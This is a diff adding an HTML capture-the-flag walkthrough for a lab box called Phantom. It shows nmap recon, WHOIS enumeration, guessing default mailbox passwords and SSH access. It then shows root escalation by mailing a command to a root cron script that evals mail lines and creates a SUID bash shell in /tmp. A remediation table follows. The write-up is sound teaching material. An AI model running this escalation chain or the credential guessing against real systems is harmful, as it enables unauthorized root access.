@@ -1,0 +1,172 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Phantom (Ulfr Labs / NESTCON) &mdash; SAMPSON QUARMY, SOKPOLI</title>
+  <meta name="description" content="Phantom walkthrough on Ulfr Labs (NESTCON): WHOIS enumeration, Dovecot POP3/IMAP access, and root escalation via mail-triggered eval injection.">
+  <link rel="stylesheet" href="../../../assets/css/main.css">
+</head>
+<body class="theme-ctf">
+  <div class="wrap">
+    <nav class="topbar" aria-label="Primary">
+      <a class="brand" href="../../../index.html">SAMPSON QUARMY, SOKPOLI <span class="handle">/@_0&times;h4sh</span></a>
+      <div class="nav-links">
+        <a href="../../../index.html">Overview</a>
+        <a href="../../../security/index.html">Security</a>
+        <a href="../../../engineering/index.html">Engineering</a>
+        <a href="../../index.html" aria-current="page">CTFs</a>
+      </div>
+    </nav>
+
+    <div class="crumb">
+      <a href="../../../security/index.html#ctfs">Security</a> /
+      <a href="../../index.html">CTFs</a> /
+      Ulfr Labs (NESTCON) / Phantom
+    </div>
+
+    <article class="writeup">
+      <div class="eyebrow">Ulfr Labs (NESTCON) &middot; Easy &middot; Linux</div>
+      <h1>Phantom</h1>
+      <p>
+        Walkthrough for Phantom on Ulfr Labs (NESTCON), combining internal WHOIS metadata discovery,
+        POP3/IMAP mailbox access, and privilege escalation via an unauthenticated mail-processing script.
+      </p>
+      <p><a href="phantom-walkthrough.pdf" target="_blank" rel="noopener">Download walkthrough PDF</a></p>
+
+      <h2>Box Summary</h2>
+      <table>
+        <tbody>
+          <tr><th>Machine</th><td>Phantom (creator: ghost)</td></tr>
+          <tr><th>Difficulty</th><td>Easy</td></tr>
+          <tr><th>OS</th><td>Linux</td></tr>
+          <tr><th>Flags</th><td>User (10 marks) &middot; Root (20 marks)</td></tr>
+          <tr><th>Techniques</th><td>WHOIS enumeration, Dovecot POP3/IMAP credential guessing, mail-triggered <code>eval</code> injection, SUID bash escalation</td></tr>
+        </tbody>
+      </table>
+
+      <h2>Phase 1: Reconnaissance</h2>
+      <p>Full TCP sweep followed by targeted version and default script scans:</p>
+      <pre><code>nmap -p- -T4 -oN nmap/full-scan.txt &lt;TARGET_IP&gt;
+nmap -sC -sV -p 22,43,110,143,993,995 -oN nmap/detail.nmap &lt;TARGET_IP&gt;</code></pre>
+      <table>
+        <thead>
+          <tr><th>Port</th><th>Service</th><th>Notes</th></tr>
+        </thead>
+        <tbody>
+          <tr><td>22</td><td>OpenSSH 9.2p1</td><td>Remote SSH access</td></tr>
+          <tr><td>43</td><td>WHOIS</td><td>Internal WHOIS server for <code>phantom.ulfr</code></td></tr>
+          <tr><td>110 / 995</td><td>POP3 / POP3S</td><td>Dovecot mail retrieval</td></tr>
+          <tr><td>143 / 993</td><td>IMAP / IMAPS</td><td>Dovecot mail retrieval</td></tr>
+        </tbody>
+      </table>
+
+      <h2>Phase 2: Enumeration</h2>
+
+      <h3>Querying the Internal WHOIS Service</h3>
+      <pre><code>whois -h &lt;TARGET_IP&gt; -p 43 "phantom.ulfr"</code></pre>
+      <p>The WHOIS response disclosed an administrative contact mailbox: <code>sysadmin@phantom.ulfr</code>.</p>
+
+      <h3>Mail Service &amp; Mailbox Access</h3>
+      <pre><code>nmap -p110,143,993,995 --script="pop3-capabilities,imap-capabilities" -sV &lt;TARGET_IP&gt;
+openssl s_client -connect &lt;TARGET_IP&gt;:993 -quiet</code></pre>
+      <p>
+        With <code>sysadmin@phantom.ulfr</code> identified, testing common default passwords against the mailbox granted
+        IMAP access. Inside the inbox was a provisioning email containing SSH credentials for user <code>james</code>
+        (password intentionally redacted here).
+      </p>
+
+      <h2>Phase 3: Initial Foothold</h2>
+      <pre><code>ssh james@&lt;TARGET_IP&gt;
+cat /home/james/user.txt</code></pre>
+      <p>Ran standard local enumeration to check scheduled jobs, scripts, and custom binaries:</p>
+      <pre><code>id
+sudo -l
+cat /etc/crontab
+ls -la /etc/cron.d/ /opt /usr/local/bin 2&gt;/dev/null
+ps aux</code></pre>
+
+      <h2>Phase 4: Privilege Escalation</h2>
+
+      <h3>Discovering /opt/mail-processor.sh</h3>
+      <pre><code>find / -iname "*mail*" 2&gt;/dev/null
+ls -l /opt/mail-processor.sh
+# -rwxr-xr-x 1 root root 377 Oct 12 09:47 /opt/mail-processor.sh</code></pre>
+      <pre><code>#!/bin/bash
+MAILBOX="/var/mail/root"
+LOCK="/tmp/.mail-proc.lock"
+
+[ -f "$LOCK" ] &amp;&amp; exit 0
+touch "$LOCK"
+
+if [ -s "$MAILBOX" ]; then
+    while IFS= read -r line; do
+        if [ "$line" = "[SYSCTL]" ]; then
+            read -r cmd
+            if [ -n "$cmd" ]; then
+                eval "$cmd"
+            fi
+        fi
+    done &lt; "$MAILBOX"
+    &gt; "$MAILBOX"
+fi
+
+rm -f "$LOCK"</code></pre>
+      <p>
+        Whenever a line in <code>/var/mail/root</code> equals <code>[SYSCTL]</code>, the script reads the following
+        line and passes it directly into <code>eval</code> without sanitization or sender verification. Any local user
+        able to invoke <code>mail</code> to <code>root</code> can execute commands under root's privileges.
+      </p>
+
+      <p>
+        <strong>Note on dead end:</strong> <code>/opt/ulfr/inject-flag.sh</code> was also found in <code>/opt/ulfr</code>,
+        but it only seeds <code>$FLAG_USER</code> and <code>$FLAG_ROOT</code> from environment variables at container/box
+        provisioning time and is not part of the escalation path.
+      </p>
+
+      <h3>Triggering Root Execution</h3>
+      <pre><code>echo -e "[SYSCTL]\ncp /bin/bash /tmp/rootbash &amp;&amp; chmod +s /tmp/rootbash" \
+  | mail -s "System Update" root</code></pre>
+      <p>Once processed, spawned a root shell using <code>-p</code> to preserve the SUID effective UID:</p>
+      <pre><code>ls -la /tmp/rootbash
+/tmp/rootbash -p
+id
+cat /root/root.txt</code></pre>
+
+      <h2>Cleanup &amp; Remediation</h2>
+      <pre><code>rm -f /tmp/rootbash</code></pre>
+      <table>
+        <thead>
+          <tr><th>Finding</th><th>Risk</th><th>Remediation</th></tr>
+        </thead>
+        <tbody>
+          <tr>
+            <td>Internal WHOIS leaks admin email</td>
+            <td>Low&ndash;Medium</td>
+            <td>Restrict port 43 access or remove internal contact records.</td>
+          </tr>
+          <tr>
+            <td>Weak mailbox password + plaintext SSH creds in email</td>
+            <td>High</td>
+            <td>Enforce strong mailbox auth and avoid emailing plaintext SSH credentials.</td>
+          </tr>
+          <tr>
+            <td>Root automation runs <code>eval</code> on untrusted mail bodies</td>
+            <td>Critical</td>
+            <td>Remove the automation or replace <code>eval</code> with an allow-listed unprivileged handler.</td>
+          </tr>
+        </tbody>
+      </table>
+    </article>
+
+    <footer>
+      <span>SAMPSON QUARMY, SOKPOLI &middot; Ulfr Labs (NESTCON) &middot; Phantom</span>
+      <div class="footer-links">
+        <a href="../../index.html">All CTFs</a>
+        <a href="../../../security/index.html#ctfs">Security Portfolio</a>
+      </div>
+    </footer>
+  </div>
+  <script src="../../../assets/js/site.js"></script>
+</body>
+</html>
